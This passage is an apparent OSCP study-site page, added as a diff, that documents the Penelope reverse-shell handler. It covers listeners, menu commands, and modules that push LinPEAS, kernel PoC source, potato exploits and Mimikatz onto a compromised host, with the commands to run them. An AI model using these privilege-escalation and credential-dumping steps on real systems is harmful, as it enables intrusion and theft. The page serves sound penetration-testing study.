@@ -1,0 +1,353 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"><meta content="width=device-width,initial-scale=1" name="viewport">
+<title>Penelope Module Guide</title>
+<meta content="Penelope shell-handler modules for OSCP: build checks, privilege-escalation script delivery, local-exploit source, potatoes, credential helpers, exam boundaries and failure routing." name="description">
+<link href="style.css" rel="stylesheet"><link href="layout.css" rel="stylesheet">
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon">
+<noscript><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a aria-current="true" href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html" aria-current="page">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="AD pages"><a href="penelope.html" aria-current="page">Penelope guide</a><a href="shell-card.html">Shell and terminal</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a></nav></header>
+<noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div></noscript>
+<main class="wrap" data-collapse="h2" id="main-content" tabindex="-1">
+<h1>Penelope module guide</h1>
+<p class="lede">Once a reverse shell lands in Penelope, its modules are the fastest way to get enumeration scripts, potatoes and local-exploit source onto the target: Kali downloads each tool and pushes it through the session, so the target needs no Internet route and you skip the manual web server, wget and cleanup steps. Modules deliver files and run scripts. They do not choose or run an exploit for you, and the one module that would (<code>traitor</code>) is disabled by <code>-O</code>.</p>
+<p class="chain-link"><strong>Have admin credentials or a hash instead of a shell?</strong> Dump from Kali with <a href="nxc-modules.html#dump-ladder">the NetExec enumerate → dump ladder</a>.</p>
+<div class="hero-meta"><span class="tag core">START WITH -O</span><span class="tag manual">NAME EACH TOOL</span><span class="tag care">CHECK YOUR BUILD</span></div>
+<div class="callout danger"><strong>OSCP boundary:</strong> the Exam Guide bans automatic exploitation tools, AI chatbots/LLMs and features inside permitted tools that do the same thing, and limits Metasploit and Meterpreter to one target. <code>-O</code>/<code>--oscp-safe</code> is Penelope's own switch, not OffSec approval. It disables exactly three modules: <code>meterpreter</code>, <code>traitor</code> and <code>ngrok</code>. It does <em>not</em> disable <code>panix</code> (persistence) or the kernel-exploit uploader, so you still have to decide about those yourself.</div>
+<div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="pen-need">What do you need?</option><option value="pen-build">Build check START HERE</option><option value="pen-cli">Listeners and connection modes</option><option value="pen-model">How modules behave</option><option value="pen-menu">Menu commands</option><option value="pen-linux">Linux privilege-escalation scripts</option><option value="pen-local-exploits">Local exploit source KERNEL LAST</option><option value="pen-windows">Windows scripts and potatoes</option><option value="pen-creds">Credential and AD helpers ADMIN / SYSTEM</option><option value="pen-pivot">Pivot agents</option><option value="pen-modules">Every module and tool key</option><option value="pen-usecases">Use cases</option><option value="pen-off">Leave these off EXAM: OFF</option><option value="pen-failure">Failure router</option><option value="pen-sources">Primary sources</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>30</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-major"><a href="#pen-need">What do you need?</a></li><li class="topic-major"><a href="#pen-build">Build check START HERE</a></li><li class="topic-minor"><a href="#pen-build-detect">Detect the build</a></li><li class="topic-minor"><a href="#pen-build-diff">Version differences that break commands</a></li><li class="topic-major"><a href="#pen-cli">Listeners and connection modes</a></li><li class="topic-minor"><a href="#pen-cli-listen">Reverse, bind, SSH and jump</a></li><li class="topic-minor"><a href="#pen-cli-session">Session behaviour, logging and file server</a></li><li class="topic-major"><a href="#pen-model">How modules behave</a></li><li class="topic-minor"><a href="#pen-model-menu">Menu, run and return</a></li><li class="topic-minor"><a href="#pen-model-output">Where files and output land</a></li><li class="topic-major"><a href="#pen-menu">Menu commands</a></li><li class="topic-major"><a href="#pen-linux">Linux privilege-escalation scripts</a></li><li class="topic-minor"><a href="#pen-linux-run">Run in memory</a></li><li class="topic-minor"><a href="#pen-linux-upload">Upload, then run with your flags</a></li><li class="topic-major"><a href="#pen-local-exploits">Local exploit source KERNEL LAST</a></li><li class="topic-major"><a href="#pen-windows">Windows scripts and potatoes</a></li><li class="topic-minor"><a href="#pen-windows-enum">Enumeration scripts</a></li><li class="topic-minor"><a href="#pen-windows-potato">Token-privilege potatoes</a></li><li class="topic-major"><a href="#pen-creds">Credential and AD helpers ADMIN / SYSTEM</a></li><li class="topic-major"><a href="#pen-pivot">Pivot agents</a></li><li class="topic-major"><a href="#pen-modules">Every module and tool key</a></li><li class="topic-major"><a href="#pen-usecases">Use cases</a></li><li class="topic-minor"><a href="#pen-usecase-catch">Catch, stabilize and keep a spare shell</a></li><li class="topic-minor"><a href="#pen-usecase-files">Move tools and loot</a></li><li class="topic-minor"><a href="#pen-usecase-script">Run a local script without writing it to disk</a></li><li class="topic-minor"><a href="#pen-usecase-pivot">Reach an internal service through the session</a></li><li class="topic-minor"><a href="#pen-usecase-ssh">Turn SSH credentials into a Penelope session</a></li><li class="topic-major"><a href="#pen-off">Leave these off EXAM: OFF</a></li><li class="topic-major"><a href="#pen-failure">Failure router</a></li><li class="topic-major"><a href="#pen-sources">Primary sources</a></li></ul><p class="topic-empty" hidden>No matching topic.</p></nav></details>
+
+<h2 id="pen-need">What do you need?</h2>
+<div role="group" aria-label="Choose a Penelope module need" class="state-grid">
+<a class="state-card urgent" href="#pen-build"><b>Shell just landed</b><span>Confirm the build, the agent and the menu key.</span></a>
+<a class="state-card" href="#pen-linux"><b>Linux privesc leads</b><span><code>run lse</code>, <code>run peass_ng</code>, pspy.</span></a>
+<a class="state-card" href="#pen-windows"><b>Windows privesc leads</b><span>WinPEAS, PrivescCheck, PowerUp, potatoes.</span></a>
+<a class="state-card" href="#pen-local-exploits"><b>Kernel exploit candidate</b><span>Upload source, read it, compile on target.</span></a>
+<a class="state-card" href="#pen-creds"><b>Credentials from a SYSTEM shell</b><span>Mimikatz/LaZagne upload, or NetExec from Kali.</span></a>
+<a class="state-card" href="#pen-usecase-catch"><b>Shell is unstable</b><span><code>maintain 2</code>, <code>spawn</code>, <code>-S</code>.</span></a>
+<a class="state-card" href="#pen-usecase-files"><b>Move tools or loot</b><span><code>upload</code> (even URLs), <code>download</code>, <code>open</code>.</span></a>
+<a class="state-card" href="#pen-usecase-ssh"><b>Only SSH credentials</b><span><code>penelope ssh user@host</code> gives a full session.</span></a>
+<a class="state-card" href="#pen-failure"><b>Module failed</b><span>Route by permission, agent, download or OS.</span></a>
+</div>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Penelope module quick map</caption><thead><tr><th>Target</th><th>Need</th><th>Menu command</th><th>What it actually does</th></tr></thead><tbody>
+<tr><td>Linux</td><td>Fast low-noise privesc pass</td><td><code>run lse</code></td><td>Runs linux-smart-enumeration in memory, level 0, in the background; output saved on Kali.</td></tr>
+<tr><td>Linux</td><td>Full privesc pass</td><td><code>run peass_ng</code></td><td>Runs the latest LinPEAS in memory in the background; output saved on Kali.</td></tr>
+<tr><td>Linux</td><td>Timers and short-lived root jobs</td><td><code>run upload_privesc_scripts pspy</code></td><td>Uploads the architecture-matched <code>pspy64</code>/<code>pspy32</code> into the shell's current directory.</td></tr>
+<tr><td>Linux</td><td>Kernel candidates</td><td><code>run linuxexploitsuggester</code></td><td>Runs linux-exploit-suggester in memory; candidates only.</td></tr>
+<tr><td>Linux</td><td>Known kernel PoC source</td><td><code>run upload_local_exploits dirtypipe</code></td><td>Uploads source to compile on the target. Kernel exploits come last.</td></tr>
+<tr><td>Windows</td><td>Privesc enumeration</td><td><code>run upload_privesc_scripts winpeas privesccheck</code></td><td>Uploads <code>winPEASany.exe</code> and <code>PrivescCheck.ps1</code>; you run them.</td></tr>
+<tr><td>Windows</td><td>SeImpersonate path</td><td><code>run upload_potato GodPotato</code></td><td>Uploads the binary. Names are case-sensitive.</td></tr>
+<tr><td>Windows</td><td>On-host credential tools</td><td><code>run upload_credump_scripts mimikatz</code></td><td>Uploads an extracted <code>mimikatz</code> folder; you run it.</td></tr>
+<tr><td>Both</td><td>Remove what Penelope uploaded</td><td><code>run cleanup</code></td><td>Deletes the files this session uploaded.</td></tr>
+</tbody></table></div>
+
+<h2 id="pen-build">Build check <span class="tag core">START HERE</span></h2>
+<div class="stack">
+<div class="panel">
+<h3 id="pen-build-detect">Detect the build</h3>
+<p class="command-context">Kali · Bash · before the exam, and again after any upgrade</p>
+<pre><button class="copy" type="button">copy</button><code>sudo apt install penelope
+penelope -v
+# 0 = older build (no upload server, no MCP); 1+ = newer build
+penelope -h | grep -c -- '--upload-dir'
+# Fetch-test every URL the modules use, then exit
+penelope -cu
+
+# Exam listener: VPN interface only, OSCP-safe mode on
+penelope -O -i tun0 -p "$LPORT"</code></pre>
+<p class="note">Decide by feature, not by version string: development builds printed <code>0.21.0</code> before and after the upload server, MCP and <code>lcd</code> were added. Kali's package was 0.21.0 when this page was checked. Inside the menu, <code>help lcd</code> tells you which <code>cd</code> behavior you have.</p>
+</div>
+<div class="panel">
+<h3 id="pen-build-diff">Version differences that break commands</h3>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Penelope build differences</caption><thead><tr><th>Behavior</th><th>v0.21.0 tag</th><th>Upstream 0.21.13</th></tr></thead><tbody>
+<tr><td>Menu <code>cd</code></td><td>Changes <strong>Kali's</strong> directory</td><td>Changes the target directory; <code>lcd</code> changes Kali's</td></tr>
+<tr><td>Upload destination</td><td>The target shell's current directory only</td><td>Current directory, or <code>upload FILE -o DIR</code></td></tr>
+<tr><td>File server</td><td><code>-s</code> serve only</td><td><code>-s</code> plus <code>-u</code>/<code>-ud</code> uploads</td></tr>
+<tr><td>MCP server</td><td>Absent</td><td><code>--mcp</code>: never connect it during the exam</td></tr>
+<tr><td>Windows privesc uploads</td><td>winpeas, winpeas_bat, powerup, privesccheck</td><td>Adds fullpowers, enablealltokenprivs</td></tr>
+<tr><td>SharpWeb tool key</td><td><code>sahrpweb</code> (upstream typo)</td><td><code>sharpweb</code></td></tr>
+</tbody></table></div>
+</div>
+</div>
+<div class="callout warn"><strong>Modules download at run time.</strong> Each module fetches the tool from its upstream repository when you run it, mostly the <code>latest</code> release. That means a new release can change behavior on exam day, and Kali needs Internet access. Run <code>penelope -cu</code> before the exam. Keep known-good copies under <code>$TOOLS</code> so you can fall back to <code>upload $TOOLS/FILE</code>.</div>
+
+<h2 id="pen-cli">Listeners and connection modes</h2>
+<div class="stack">
+<div class="panel">
+<h3 id="pen-cli-listen">Reverse, bind, SSH and jump</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>penelope -l                                   # list interfaces and IPs
+penelope -O -i tun0 -p "$LPORT"               # exam default: VPN only, OSCP-safe
+penelope -O -i tun0 -p 4444,443,80            # several ports at once
+penelope -O -i tun0 -p "$LPORT" -a            # print ready-made payloads for this listener
+penelope -O -c "$IP" -p 5555                  # connect to a bind shell
+penelope -O ssh "$U@$IP"                      # SSH login → reverse shell back into Penelope
+penelope -O -i tun0 -p "$LPORT" -j 10.10.20.5:4444   # payloads point at a pivot's forwarded port</code></pre>
+<p class="note">Penelope reads <code>-p</code> differently in each mode: listening ports, the bind-shell port, or the file-server port. The <code>ssh</code> mode runs your normal <code>ssh</code> command and appends a one-line reverse shell back to the IP you connected from. That turns plain SSH credentials into a full Penelope session with upload, download and modules. <code>-j HOST:PORT</code> is for callbacks that go through a pivot: payloads, <code>spawn</code> and <code>maintain</code> use the jump endpoint instead of your own address.</p>
+</div>
+<div class="panel">
+<h3 id="pen-cli-session">Session behaviour, logging and file server</h3>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Penelope session and logging switches</caption><thead><tr><th>Switch</th><th>Effect</th><th>Use when</th></tr></thead><tbody>
+<tr><td><code>-m N</code></td><td>Keep N shells per target (runs <code>spawn</code> for you)</td><td>An unstable exploit: one spare shell.</td></tr>
+<tr><td><code>-S</code></td><td>Accept only the first session</td><td>The payload fires repeatedly (cron, web refresh).</td></tr>
+<tr><td><code>-ms N</code></td><td>Max sessions per host (default 5; 0 rejects new ones)</td><td>Same reason, softer limit.</td></tr>
+<tr><td><code>-C</code></td><td>Don't auto-attach to new sessions</td><td>Catching several targets at once.</td></tr>
+<tr><td><code>-U</code></td><td>Don't auto-upgrade to a PTY</td><td>The upgrade breaks a fragile shell.</td></tr>
+<tr><td><code>-M</code></td><td>Start in the main menu</td><td>Set up listeners from the menu.</td></tr>
+<tr><td><code>-L</code> / <code>-T</code> / <code>-CT</code></td><td>No session logs / no timestamps / uncoloured timestamps</td><td>Keep <strong>logs on</strong> for the exam: they are your evidence.</td></tr>
+<tr><td><code>-s [PATH…] -p 8000</code></td><td>HTTP file server for the files or folders given; <code>-prefix</code> sets a URL path</td><td>Serve tools when you have no session yet.</td></tr>
+<tr><td><code>-cu</code> / <code>-v</code></td><td>Fetch-test module URLs / print version</td><td>Pre-exam check.</td></tr>
+</tbody></table></div>
+<p class="note">Defaults (port, interface, maintain count and so on) can be set in <code>~/.penelope/peneloperc</code> and reloaded from the menu with <code>reload</code>.</p>
+</div>
+</div>
+
+<h2 id="pen-model">How modules behave</h2>
+<div class="stack">
+<div class="panel">
+<h3 id="pen-model-menu">Menu, run and return</h3>
+<pre><button class="copy" type="button">copy</button><code># Target shell first: stand in a writable staging directory
+cd /dev/shm        # Linux; check with: [ -w . ] &amp;&amp; echo writable
+cd C:\Windows\Temp # Windows CMD (PowerShell: Set-Location $env:TEMP)
+
+# Open the menu: F12 (PTY session) · Ctrl-D (readline session)
+modules            # list modules this build provides
+help run
+run upload_privesc_scripts pspy   # name each tool you want
+interact           # back to the shell
+run cleanup        # from the menu, when finished</code></pre>
+<p class="note"><code>run MODULE</code> with no tool names uploads every tool that module knows. That is noisy and slow, so always name the tools. <code>upload_local_exploits</code> is the exception: it refuses to run until you choose one.</p>
+</div>
+<div class="panel">
+<h3 id="pen-model-output">Where files and output land</h3>
+<dl class="module-facts"><dt>Uploads</dt><dd>The target shell's current directory, after a write check. If it says <em>Permission denied</em>, change directory in the shell and run the module again.</dd><dt>Background scripts</dt><dd><code>lse</code>, <code>peass_ng</code> and <code>linuxexploitsuggester</code> are fed to the target interpreter through the session, not written to target disk. Output streams to <code>~/.penelope/sessions/HOST/scripts/TIMESTAMP-output.txt</code>, with the downloaded script saved beside it.</dd><dt>No GUI</dt><dd>Penelope prints a <code>tail -n +1 -f …output.txt</code> command. Run it in a second tmux pane and keep working in the shell.</dd><dt>Session logs</dt><dd><code>~/.penelope/sessions/HOST/*.log</code> hold everything typed and printed, including credentials. Handle them as loot.</dd></dl>
+</div>
+</div>
+<div class="callout"><strong>The agent matters.</strong> When the target has Python, Penelope deploys its agent and gives you a PTY with F12 as the menu key. Without Python, it offers to upload a standalone Python build. That is a large write onto the target, so declining (option 4) is a reasonable default. You then get a readline session with Ctrl-D as the menu key. Background script execution is listed upstream as Unix-only, and from the source it appears to depend on the agent. In a no-agent session, use <code>upload_privesc_scripts</code> and run the file yourself.</div>
+
+<h2 id="pen-menu">Menu commands</h2>
+<p class="note">Open the menu with F12 (PTY session) or Ctrl-D (readline session). <code>help COMMAND</code> shows the syntax, and <code>help -a</code> shows every command. All of these were read from the v0.21.0 source.</p>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Every Penelope menu command</caption><thead><tr><th>Command</th><th>What it does</th><th>Limits</th></tr></thead><tbody>
+<tr><td><code>sessions [ID]</code> · <code>use ID|none</code> · <code>interact [ID]</code></td><td>List sessions, select one, attach to it.</td><td>—</td></tr>
+<tr><td><code>kill [ID|*]</code></td><td>Close one session or all of them.</td><td>—</td></tr>
+<tr><td><code>upload GLOB|URL…</code></td><td>Push Kali files or folders, or download a URL on Kali and push it. The target needs no Internet route.</td><td>Lands in the shell's current directory (v0.21.0).</td></tr>
+<tr><td><code>download GLOB…</code> · <code>open GLOB…</code></td><td>Pull files or folders into the session folder. <code>open</code> also opens them on Kali.</td><td>—</td></tr>
+<tr><td><code>script FILE|URL</code></td><td>Run a local or URL script in memory and save its output on Kali as it streams.</td><td>Needs the agent (Unix).</td></tr>
+<tr><td><code>run MODULE [TOOLS]</code> · <code>modules</code></td><td>Run a module. List the modules this build has.</td><td>See <a href="#pen-modules">every module</a>.</td></tr>
+<tr><td><code>spawn [PORT] [HOST]</code></td><td>Start another shell from this one: same type (reverse or bind), or to another port or host.</td><td>Unix only.</td></tr>
+<tr><td><code>maintain N</code></td><td>Keep N shells per target. <code>maintain 1</code> turns it off.</td><td>Unix only (uses <code>spawn</code>).</td></tr>
+<tr><td><code>upgrade</code></td><td>Upgrade the session to a PTY (automatic unless you started with <code>-U</code>).</td><td>Unix.</td></tr>
+<tr><td><code>portfwd [LHOST:]LPORT -&gt; RHOST:RPORT</code></td><td>Forward one Kali port to a host the target can reach. <code>&lt;-</code> forwards the other way.</td><td>Needs the agent (Unix).</td></tr>
+<tr><td><code>exec CMD</code></td><td>Run one remote command and print the output without attaching.</td><td>—</td></tr>
+<tr><td><code>listeners [add -i IF -p PORT | stop ID]</code></td><td>Show, add or stop listeners without restarting.</td><td>—</td></tr>
+<tr><td><code>connect HOST PORT</code></td><td>Connect to a bind shell from the menu.</td><td>—</td></tr>
+<tr><td><code>payloads [IFACE]</code></td><td>Print reverse-shell payloads for the active listeners.</td><td>—</td></tr>
+<tr><td><code>dir [ID]</code></td><td>Open the session's local folder (logs, downloads, script output).</td><td>Needs a desktop.</td></tr>
+<tr><td><code>cd [PATH]</code></td><td>v0.21.0: changes <strong>Kali's</strong> directory, which affects relative upload paths. Newer builds: changes the target directory, and <code>lcd</code> is Kali's.</td><td><a href="#pen-build-diff">Build differences</a></td></tr>
+<tr><td><code>history</code> · <code>reset</code> · <code>reload</code> · <code>help</code> · <code>exit</code></td><td>Menu history, reset the local terminal, re-read <code>peneloperc</code>, help, quit Penelope.</td><td>—</td></tr>
+</tbody></table></div>
+
+<h2 id="pen-linux">Linux privilege-escalation scripts</h2>
+<div class="stack">
+<div class="panel">
+<h3 id="pen-linux-run">Run in memory</h3>
+<p class="command-context">Penelope menu · Linux session with agent</p>
+<pre><button class="copy" type="button">copy</button><code>run lse                     # fast pass, level 0, background
+run peass_ng                # LinPEAS, background; read it while you work
+run linuxexploitsuggester   # kernel candidates only, after config paths</code></pre>
+<p class="command-context">Kali · second tmux pane</p>
+<pre><button class="copy" type="button">copy</button><code>ls -t ~/.penelope/sessions/*/scripts/*output.txt | head -3
+less -R "$(ls -t ~/.penelope/sessions/*/scripts/*output.txt | head -1)"</code></pre>
+<p class="note">Keep doing the <a href="privesc.html#linux-privilege-escalation-manual-fallback">manual first pass</a> in the shell while the scripts run. A script finding is a lead. Confirm it by hand before you act on it.</p>
+</div>
+<div class="panel">
+<h3 id="pen-linux-upload">Upload, then run with your flags</h3>
+<p class="command-context">Penelope menu, then target shell</p>
+<pre><button class="copy" type="button">copy</button><code>run upload_privesc_scripts lse pspy
+interact
+chmod 700 lse.sh pspy64
+./lse.sh -i -l1                 # deeper than run lse's level 0
+./pspy64 -p | tee pspy.log      # watch a full timer cycle
+
+# Containers: run upload_privesc_scripts deepce</code></pre>
+<p class="note">Upload instead of running in memory when you need flags (<code>-l1</code>, <code>-s</code>), when the session has no agent, or when you want pspy running for several minutes. On 32-bit targets the module uploads <code>pspy32</code>.</p>
+</div>
+</div>
+
+<h2 id="pen-local-exploits">Local exploit source <span class="tag care">KERNEL LAST</span></h2>
+<pre><button class="copy" type="button">copy</button><code># Penelope menu · Linux · only after the kernel candidate is confirmed
+run upload_local_exploits dirtypipe   # folder dirtypipe/ with exploit-1.c, exploit-2.c
+run upload_local_exploits dirtyfrag   # exp.c
+interact
+# Read the source first, then compile on the target
+cd dirtypipe &amp;&amp; gcc exploit-1.c -o exploit-1</code></pre>
+<div class="callout warn"><strong>Delivery, not selection.</strong> The module only uploads upstream PoC source. Match the kernel build, vendor backports, architecture and every prerequisite yourself (<a href="privesc.html#linux-privilege-escalation-kernel-triage">kernel triage</a>). A kernel PoC can crash the host, so try safer paths first. If <code>gcc</code> is missing, compile a matching static build on Kali and <code>upload</code> it.</div>
+
+<h2 id="pen-windows">Windows scripts and potatoes</h2>
+<div class="callout"><strong>Windows sessions are experimental upstream.</strong> They get readline rather than a PTY, and no background script execution. Uploads and downloads work. When WinRM or SMB credentials work, <a href="evil-winrm.html"><code>evil-winrm</code></a> or <a href="nxc-modules.html#protocols">NetExec</a> may be the steadier channel.</div>
+<div class="stack">
+<div class="panel">
+<h3 id="pen-windows-enum">Enumeration scripts</h3>
+<p class="command-context">Penelope menu · Windows session in a writable directory</p>
+<pre><button class="copy" type="button">copy</button><code>run upload_privesc_scripts winpeas privesccheck
+run upload_privesc_scripts powerup        # optional third opinion
+interact
+.\winPEASany.exe quiet
+powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"
+powershell -ep bypass -c ". .\PowerUp.ps1; Invoke-AllChecks"</code></pre>
+<p class="note">Use <code>winpeas_bat</code> when .NET execution is blocked. Leave PrivescCheck's Risky, Experimental, Audit and Force switches off unless you have a reason (<a href="privesc.html#windows-privilege-escalation-second-pass">second-pass rules</a>).</p>
+</div>
+<div class="panel">
+<h3 id="pen-windows-potato">Token-privilege potatoes</h3>
+<p class="command-context">Penelope menu · after <code>whoami /priv</code> shows the privilege</p>
+<pre><button class="copy" type="button">copy</button><code>run upload_potato GodPotato      # exact case: GodPotato · SigmaPotato · PrintSpoofer
+interact
+.\GodPotato-NET4.exe -cmd "cmd /c whoami"
+# PrintSpoofer: the module picks PrintSpoofer64/32 by architecture
+.\PrintSpoofer64.exe -i -c powershell.exe</code></pre>
+<p class="note">Lowercase names fail as <em>Unknown tool</em>. The prerequisites are in <a href="privesc.html#windows-privilege-escalation-token-privileges">Token privileges</a>: privilege state, build, architecture and a trigger path.</p>
+</div>
+</div>
+
+<h2 id="pen-creds">Credential and AD helpers <span class="tag care">ADMIN / SYSTEM</span></h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Choose NetExec or a Penelope upload for credentials</caption><thead><tr><th>You hold</th><th>First choice</th><th>Why</th></tr></thead><tbody>
+<tr><td>Admin password or NT hash, SMB reachable</td><td><a href="nxc-modules.html#dump-ladder">NetExec from Kali</a>: <code>--sam --lsa</code>, then <code>-M lsassy</code></td><td>No upload, output parsed into the nxc database, and you can reuse it across hosts.</td></tr>
+<tr><td>SYSTEM shell only (for example after a potato)</td><td><code>run upload_credump_scripts mimikatz</code></td><td>No reusable credential yet; work on the host.</td></tr>
